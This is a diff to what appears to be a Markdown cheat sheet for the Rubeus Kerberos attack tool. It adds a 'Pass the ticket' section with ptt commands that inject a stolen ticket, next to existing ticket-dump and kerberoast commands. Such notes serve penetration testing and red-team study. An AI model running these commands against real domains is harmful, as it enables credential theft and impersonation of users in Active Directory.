@@ -32,6 +32,11 @@ Rubeus.exe dump /luid:<luid> /service:<service>
 Rubeus.exe kerberoast
 ```
 
+## Pass the ticket
 
+```
+Rubeus.exe ptt /luid:<luid> /ticket:<base64 encoded ticket>
+Rubeus.exe ptt /ticket:<.kirbi file>
+```
 
 
